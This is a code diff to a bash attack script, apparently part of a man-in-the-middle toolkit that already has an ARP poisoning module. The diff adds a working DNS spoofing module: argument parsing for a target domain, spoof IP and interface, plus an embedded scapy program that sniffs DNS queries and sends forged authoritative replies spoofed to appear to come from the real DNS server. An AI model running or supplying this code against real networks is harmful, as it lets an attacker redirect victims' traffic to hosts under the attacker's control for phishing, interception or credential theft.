@@ -6,7 +6,7 @@ usage() {
     echo ""
     echo "Module specific usage:"
     echo "  $0 arp <victim ip> [--dryrun]"
-    echo "  $0 dns [--dryrun]" # Placeholder for now
+    echo "  $0 dns --domain <X> --spoof-ip <Y> --interface <iface> [--dryrun]"
     echo "  $0 ssl [--dryrun]" # Placeholder for now
     echo ""
     echo "General options:"
@@ -54,6 +54,21 @@ validateGeneralFlags() {
                 usage
                 exit 0
                 ;;
+            
+            --domain)
+                targetDomain="$2"   
+                shift 2             
+                ;;
+
+            --spoof-ip)
+                spoofIP="$2"
+                shift 2
+                ;;
+            
+            --interface)
+                interface="$2"
+                shift 2
+                ;;
 
             *)
                 echo "Error: Unknown option $1"
@@ -79,7 +94,20 @@ validateModuleArguments() {
             ;;
 
         dns)
-            # TODO: Add dns parameter validation
+            if [ -z "$targetDomain" ]; then 
+                echo "Error: dns requires --domain"; 
+                return 1; 
+            fi
+
+            if [ -z "$spoofIP" ]; then 
+                echo "Error: dns requires --spoof-ip"; 
+                return 1; 
+            fi
+
+            if [ -z "$interface" ]; then
+                echo "Error: dns requires --interface";
+                return 1;
+            fi
             ;;
 
         ssl)
@@ -170,6 +198,9 @@ arpPoison() {
 main() {
     local module=""
     local value=""
+    local targetDomain=""
+    local spoofIP=""
+    local interface=""
     local dryRun=false
 
     # Check if help was requested
@@ -241,9 +272,16 @@ main() {
         ;;
 
     dns)
-        echo "Executing DNS"
+        if [ "$dryRun" = true ]; then
+            echo "[DRY RUN] Would DNS spoof the domain"
+            return 0
+        fi
 
-        # TODO: DNS checks and execution
+        echo "Executing DNS spoofing"
+
+        checkDependency python3 || exit 1
+        dnsSpoof "$targetDomain" "$spoofIP" "$interface"
+
         ;;
 
     ssl)
@@ -252,6 +290,63 @@ main() {
         # TODO: SSL checks and execution
         ;;
 esac
+}
+
+# Surprise surprise: creates python script through scapy to perform the dns spoofing
+dnsSpoofThroughScapy() {
+    local targetDomain="$1"     
+    local spoofIP="$2"          
+    local interface="$3"
+
+    checkPythonDependency || exit 1
+
+    python3 - "$targetDomain" "$spoofIP" "$interface" <<'PYTHON'
+
+from scapy.all import sniff, sendp, Ether, IP, UDP, DNS, DNSRR, get_if_hwaddr
+import sys
+targetDomain = sys.argv[1]
+spoofIP      = sys.argv[2]
+interface    = sys.argv[3]
+
+def handle(packet):
+    # only DNS queries
+    if not packet.haslayer(DNS) or packet[DNS].qr != 0:
+        return
+    qname = packet[DNS].qd.qname.decode().rstrip('.')
+    if qname != targetDomain:
+        return
+
+    # copy the fields out of the real query
+    txid    = packet[DNS].id
+    srcport = packet[UDP].sport
+    victimIP     = packet[IP].src
+    vMAC    = packet[Ether].src
+    serverIP     = packet[IP].dst
+
+    # build the forged reply
+    forged = (
+        Ether(src=get_if_hwaddr(interface), dst=vMAC) /   
+        IP(src=serverIP, dst=victimIP) /                            # to look like it came from the DNS server
+        UDP(sport=53, dport=srcport) /                    
+        DNS(
+            id=txid,                
+            qr=1, aa=1,              
+            qd=packet[DNS].qd,       # echo the original question section
+            an=DNSRR(rrname=qname, rdata=spoofIP, ttl=300) 
+        )
+    )
+    sendp(forged, iface=interface, verbose=0)
+
+sniff(iface=interface, filter="udp port 53", prn=handle, store=0)
+PYTHON
+}
+
+dnsSpoof() {
+    local targetDomain="$1"
+    local spoofIP="$2"
+    local interface="$3"
+    echo "DNS spoofing $targetDomain -> $spoofIP -> $interface"
+    dnsSpoofThroughScapy "$targetDomain" "$spoofIP" "$interface"
 }
 
 main "$@"
